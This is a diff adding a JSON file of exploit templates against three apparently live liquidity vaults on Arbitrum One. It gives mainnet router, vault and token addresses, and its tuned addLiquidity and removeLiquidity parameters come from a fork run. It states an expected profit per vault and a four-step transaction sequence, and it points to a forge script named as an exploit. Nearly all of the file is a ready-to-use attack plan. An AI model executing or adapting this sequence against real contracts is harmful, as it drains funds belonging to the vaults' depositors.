@@ -1,0 +1,47 @@
+{
+  "chain_id": 42161,
+  "network": "Arbitrum One",
+  "note": "Unsigned templates only. No key, nonce or signature. Exact calldata is produced by forge script/Ex104Exploit.s.sol; burnAmount equals vault.current(sender) after addLiquidity (observed on fork: 2059 for vault0, 21799833350221 for vault2, 148 for vault4).",
+  "legacy_router": "0xb02f47f326586a78c0a4b77762a068adF1aE12aD",
+  "vaults": [
+    {
+      "id": 0,
+      "vault": "0xC0CD6C42Ab4535E012Ffa9BC98469073b20eC450",
+      "tokens": ["ARB", "USDC"],
+      "token0": "0x912CE59144191C1204E64559FE8253a0e49E6548",
+      "token1": "0xaf88d065e77c8cC2239327C5EDb3A432268e5831",
+      "addLiquidity_args": [10000000000000000, 2059, 0, 0, 0],
+      "fork_current_minted": 2059,
+      "removeLiquidity_burnAmount": 2059,
+      "expected_profit": {"ARB_wei": "686348644091389019", "USDC_units": "141326"}
+    },
+    {
+      "id": 2,
+      "vault": "0x4491DBE73BCdabda37e7af060C5cA88A440aAc51",
+      "tokens": ["WETH", "ARB"],
+      "token0": "0x82aF49447D8a07e3bd95BD0d56f35241523fBab1",
+      "token1": "0x912CE59144191C1204E64559FE8253a0e49E6548",
+      "addLiquidity_args": [1000000000000000, 1000000000000000000, 0, 0, 0],
+      "fork_current_minted": 21799833350221,
+      "removeLiquidity_burnAmount": 21799833350221,
+      "expected_profit": {"WETH_wei": "48194589437053", "ARB_wei": "2210777883610011195"}
+    },
+    {
+      "id": 4,
+      "vault": "0xDE28B7760bded7A8F3807e71A735Ed0eea6BAC59",
+      "tokens": ["WBTC", "WETH"],
+      "token0": "0x2f2a2543B76A4166549F7aaB2e75Bef0aefC5B0f",
+      "token1": "0x82aF49447D8a07e3bd95BD0d56f35241523fBab1",
+      "addLiquidity_args": [148, 1000000000000000, 0, 0, 0],
+      "fork_current_minted": 148,
+      "removeLiquidity_burnAmount": 148,
+      "expected_profit": {"WBTC_sats": "130", "WETH_wei": "874380934911810"}
+    }
+  ],
+  "transaction_sequence_per_vault": [
+    "approve token0 and token1 to legacy_router (if needed)",
+    "router.addLiquidity((seed0, seed1, 0, 0, 0, vault, sender, 0x0))",
+    "read vault.current(sender)",
+    "router.removeLiquidity((current, 0, 0, vault, sender, 0x0, false))"
+  ]
+}
